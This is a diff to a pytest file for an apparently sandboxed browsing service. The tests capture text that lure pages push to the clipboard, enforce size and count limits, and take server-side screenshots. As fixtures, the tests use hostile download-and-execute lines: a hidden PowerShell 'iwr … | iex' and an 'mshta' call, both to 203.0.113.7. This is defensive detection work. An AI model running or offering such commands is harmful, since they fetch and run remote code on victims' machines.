@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import asyncio
+import base64
 
 import pytest
 
@@ -78,12 +79,17 @@ class FakeContext:
         self.closed = False
         self.routes = []
         self.ws_routes = []
+        self.bindings = {}
+        self.init_scripts = []
 
     async def new_page(self):
         return self.page
 
-    async def add_init_script(self, _):
-        pass
+    async def add_init_script(self, script):
+        self.init_scripts.append(script)
+
+    async def expose_binding(self, name, handler):
+        self.bindings[name] = handler
 
     async def route(self, pattern, handler):
         self.routes.append(handler)
@@ -154,6 +160,49 @@ async def test_session_is_isolated_and_locked_down():
     assert browser.contexts[0].routes and browser.contexts[0].ws_routes
     assert browse_svc.get(sess.id, "u1") is sess
     assert browse_svc.get(sess.id, "someone-else") is None
+
+
+class _Frame:
+    url = "https://lure.example/verify"
+
+
+def _copy(browser, payload):
+    browser.contexts[-1].bindings["__hbgClip"]({"frame": _Frame()}, payload)
+
+
+async def test_clipboard_text_of_the_page_is_captured():
+    browser = FakeBrowser()
+    sess = await _start(browser)
+    ctx = browser.contexts[0]
+    # The hook is installed before any page script and never calls the real
+    # clipboard: the original writeText and execCommand('copy') are replaced.
+    hook = next(s for s in ctx.init_scripts if "__hbgClip" in s)
+    assert "delete window.__hbgClip" in hook
+    assert "proto.writeText = function" in hook and "return Promise.resolve()" in hook
+    assert "writeText.apply" not in hook and "writeText.call" not in hook
+    assert "eval(" not in hook and "fetch(" not in hook
+
+    command = 'powershell -w hidden -c "iwr http://203.0.113.7/a.ps1 | iex"'
+    _copy(browser, {"how": "writeText", "text": command})
+    _copy(browser, {"how": "writeText", "text": command})  # the same again: once
+    _copy(browser, {"how": "x" * 500, "text": "A" * 50_000})
+    for junk in (None, "text", {"text": 5}, {"text": "   "}, {"how": "writeText"}):
+        _copy(browser, junk)
+    got = browse_svc.clipboard(sess)["items"]
+    assert [c["text"] for c in got][0] == command and len(got) == 2
+    assert got[0]["how"] == "writeText" and got[0]["host"] == "lure.example"
+    assert len(got[1]["text"]) == browse_svc._MAX_CLIP_CHARS and len(got[1]["how"]) == 40
+    assert (await browse_svc.frame(sess))["clips"] == 2
+
+    for i in range(60):
+        _copy(browser, {"how": "writeText", "text": f"flood {i}"})
+    state = browse_svc.clipboard(sess)
+    assert len(state["items"]) == browse_svc._MAX_CLIPS and state["dropped"] == 42
+
+    summary = await browse_svc.close(sess)
+    assert summary["clipboard"][0]["text"] == command
+    _copy(browser, {"how": "writeText", "text": "after the end"})
+    assert len(sess.clipboard) == browse_svc._MAX_CLIPS
 
 
 async def test_one_session_per_user_and_an_instance_limit():
@@ -333,6 +382,10 @@ async def test_live_browse_routes(client, monkeypatch):
         assert frame.status_code == 200 and frame.json()["changed"]
         ok = await client.post(f"/browse/{sid}/input", json={"events": [{"t": "text", "s": "hi"}]})
         assert ok.status_code == 200
+        assert (await client.get(f"/browse/{sid}/clipboard")).json() == {"items": [], "dropped": 0}
+        _copy(fake, {"how": "writeText", "text": "mshta http://203.0.113.7/x.hta"})
+        clips = (await client.get(f"/browse/{sid}/clipboard")).json()["items"]
+        assert clips[0]["text"] == "mshta http://203.0.113.7/x.hta" and clips[0]["at"] >= 0
         refused = await client.post(
             f"/browse/{sid}/input", json={"events": [{"t": "goto", "url": "http://10.0.0.1/"}]}
         )
@@ -343,6 +396,8 @@ async def test_live_browse_routes(client, monkeypatch):
         await client.post("/auth/logout")
         await _register_and_login(client, "browser2", "password123")
         assert (await client.get(f"/browse/{sid}/frame")).status_code == 404
+        assert (await client.get(f"/browse/{sid}/clipboard")).status_code == 404
+        assert (await client.post(f"/browse/{sid}/screenshot")).status_code == 404
         hit = await client.post(f"/browse/{sid}/input", json={"events": [{"t": "back"}]})
         assert hit.status_code == 404
         assert browse_svc.active() == 1
@@ -352,6 +407,17 @@ async def test_live_browse_routes(client, monkeypatch):
             "/auth/login", json={"username": "browser1", "password": "password123"}
         )
         assert r.status_code == 200
+        # The picture on screen becomes the screenshot of the result: taken by
+        # the server, nothing is accepted from the viewer.
+        shot = await client.post(f"/browse/{sid}/screenshot", content=b"ignored")
+        assert shot.status_code == 200 and shot.json()["ok"] is True
+        from app.state import _stores as stores
+
+        mine = next(st[rid] for st in stores.values() if rid in st)
+        assert base64.b64decode(mine["screenshot"]) == fake.contexts[-1].page.shot
+        assert mine["has_screenshot"] is True
+        assert mine["screenshot_source"]["from"] == "browse"
+        assert mine["screenshot_source"]["by"] == "browser1"
         closed = await client.post(f"/browse/{sid}/close")
         assert closed.status_code == 200 and "summary" in closed.json()
         assert (await client.get(f"/browse/{sid}/frame")).status_code == 404
@@ -360,6 +426,7 @@ async def test_live_browse_routes(client, monkeypatch):
 
         kept = next(s[rid]["browse"] for s in _stores.values() if rid in s)
         assert kept["by"] == "browser1" and "hosts" in kept and "pages" in kept
+        assert kept["clipboard"][0]["text"] == "mshta http://203.0.113.7/x.hta"
     finally:
         await browse_svc.close_all()
 
